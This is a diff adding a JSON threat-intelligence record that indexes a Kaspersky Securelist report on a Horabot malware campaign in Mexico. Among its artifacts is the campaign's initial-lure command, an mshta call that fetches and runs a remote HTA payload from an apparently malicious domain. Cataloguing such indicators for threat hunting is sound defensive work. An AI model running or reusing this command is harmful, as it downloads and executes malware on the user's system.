@@ -1,0 +1,27 @@
+{
+ "id": "2026-03-18-securelist-the-soc-files-time-to-sapecar-unpacking-a-new-horabot-campaign",
+ "source": "securelist",
+ "sourceName": "Kaspersky Securelist",
+ "title": "The SOC Files: Time to “Sapecar”. Unpacking a new Horabot campaign in Mexico",
+ "url": "https://securelist.com/horabot-campaign/119033/",
+ "published": "2026-03-18",
+ "summary": "Kaspersky SOC uncovered and analyzed a complex Horabot campaign in Mexico. In this article we share insights into how it is unleashed and how to hunt for this threat.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "YARA rules",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mshta https://evs.grupotuis.buzz/0capcha17/DMEENLIGGB.hta",
+   "program": "mshta.exe",
+   "section": "Stage 1: Initial lure"
+  }
+ ]
+}
